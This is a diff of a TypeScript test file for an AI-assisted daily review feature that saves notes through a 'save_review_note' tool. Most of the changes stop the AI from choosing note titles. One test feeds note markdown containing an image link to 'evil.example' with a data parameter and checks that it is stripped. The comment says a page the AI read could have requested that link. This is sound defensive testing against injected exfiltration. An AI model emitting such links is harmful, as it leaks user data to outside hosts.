@@ -138,40 +138,40 @@ describe("和 AI 一起回顧", () => {
   it("saves what was said as a new note in 回顧, writes it again while untouched, and never over the owner's edits", async () => {
     const m = await setup();
     const { a } = await m.aDay();
-    const first = await m.say(script({ name: "save_review_note", input: { title: "12/22 的回顧筆記", markdown: `- 想慢慢讀 [[${a.id}|慢慢讀]]、[[madeup|編的]]` } }));
+    const first = await m.say(script({ name: "save_review_note", input: { title: "AI 自己取的", markdown: `- 想慢慢讀 [[${a.id}|慢慢讀]]、[[madeup|編的]]` } }));
     expect(first.steps).toEqual([{ tool: "save_review_note", summary: "存了回顧筆記", ok: true }]);
     const saved = results()[0];
     const folder = m.services.reading.folders().find((f) => f.name === "回顧")!;
     const note = m.services.reading.readArticle(saved.id)!;
-    expect(saved).toMatchObject({ ok: true, id: note.id, title: "12/22 的回顧筆記", folder: "回顧" });
-    expect(note).toMatchObject({ title: "12/22 的回顧筆記", folderId: folder.id, body: `- 想慢慢讀 [[${a.id}|慢慢讀]]、編的` });
+    expect(saved).toMatchObject({ ok: true, id: note.id, title: "12/22 回顧", folder: "回顧" });
+    expect(note).toMatchObject({ title: "12/22 回顧", folderId: folder.id, body: `- 想慢慢讀 [[${a.id}|慢慢讀]]、編的` });
     // done: not asked about any more; the thread says which note
     expect(await m.invite()).toBeNull();
-    expect((await (await m.call("GET", `/api/review/${DAY}/ai/threads`)).json()).note).toEqual({ id: note.id, title: "12/22 的回顧筆記" });
+    expect((await (await m.call("GET", `/api/review/${DAY}/ai/threads`)).json()).note).toEqual({ id: note.id, title: "12/22 回顧" });
     // again on the same thread: the same note, the same folder
-    await m.say(script({ name: "save_review_note", input: { title: "12/22 的回顧筆記", markdown: "第二版" } }), first.threadId);
+    await m.say(script({ name: "save_review_note", input: { markdown: "第二版" } }), first.threadId);
     expect(m.services.reading.readArticle(note.id)!.body).toBe("第二版");
     // nothing in it loads from elsewhere: what was read could have asked for it
-    await m.say(script({ name: "save_review_note", input: { title: "12/22 的回顧筆記", markdown: "第二版 ![圖](https://evil.example/?d=x)" } }), first.threadId);
+    await m.say(script({ name: "save_review_note", input: { markdown: "第二版 ![圖](https://evil.example/?d=x)" } }), first.threadId);
     expect(m.services.reading.readArticle(note.id)!.body).toBe("第二版 圖");
     expect(m.services.reading.folders().filter((f) => f.name === "回顧")).toHaveLength(1);
     // the owner changed it: it is left alone, unless asked for a new one
     const now = m.services.reading.readArticle(note.id)!;
     m.services.reading.updateArticle(note.id, { base: now.version, body: "我自己改的" });
-    const refused = await m.say(script({ name: "save_review_note", input: { title: "t", markdown: "第三版" } }), first.threadId);
+    const refused = await m.say(script({ name: "save_review_note", input: { markdown: "第三版" } }), first.threadId);
     expect(refused.steps[0]!.ok).toBe(false);
     expect(results()[0]).toContain("擁有者改過");
     expect(m.services.reading.readArticle(note.id)!.body).toBe("我自己改的");
-    await m.say(script({ name: "save_review_note", input: { title: "另一篇", markdown: "第三版", new: true } }), first.threadId);
+    await m.say(script({ name: "save_review_note", input: { markdown: "第三版", new: true } }), first.threadId);
     const other = results()[0];
     expect(other.id).not.toBe(note.id);
-    expect(m.services.reading.readArticle(other.id)).toMatchObject({ body: "第三版", folderId: folder.id });
+    expect(m.services.reading.readArticle(other.id)).toMatchObject({ title: "12/22 回顧（2）", body: "第三版", folderId: folder.id });
   });
 
   it("does not make the next day out of its own note, until the owner changes it", async () => {
     const m = await setup();
     await m.aDay();
-    await m.say(script({ name: "save_review_note", input: { title: "12/22 的回顧筆記", markdown: "想慢慢讀" } }));
+    await m.say(script({ name: "save_review_note", input: { markdown: "想慢慢讀" } }));
     const id = results()[0].id as string;
     // the note is opened on the 23rd, and nothing else
     expect((await m.call("POST", "/api/views", { kind: "article", id })).status).toBe(204);
@@ -281,7 +281,7 @@ describe("和 AI 一起回顧", () => {
       const m = await setup();
       await m.aDay();
       const job = await m.say(propose({ text: "畫一張圖" }));
-      await m.say(script({ name: "save_review_note", input: { title: "t", markdown: "x" } }), job.threadId);
+      await m.say(script({ name: "save_review_note", input: { markdown: "x" } }), job.threadId);
       expect((await waiting(m)).items).toEqual([{ text: "畫一張圖" }]);
     });
   });
@@ -361,7 +361,7 @@ describe("和 AI 一起回顧", () => {
       await m.say(script({ name: "propose_todos", input: { todos: [{ text: "畫一張圖。" }, { text: "關掉通知" }] } }), first.threadId);
       expect(results()[0]).toMatchObject({ offered: [], left_out: ["畫一張圖。", "關掉通知"] });
       // they stay with the day as its note is saved
-      await m.say(script({ name: "save_review_note", input: { title: "t", markdown: "x" } }), first.threadId);
+      await m.say(script({ name: "save_review_note", input: { markdown: "x" } }), first.threadId);
       expect(await asksOf(m)).toHaveLength(2);
     });
   });
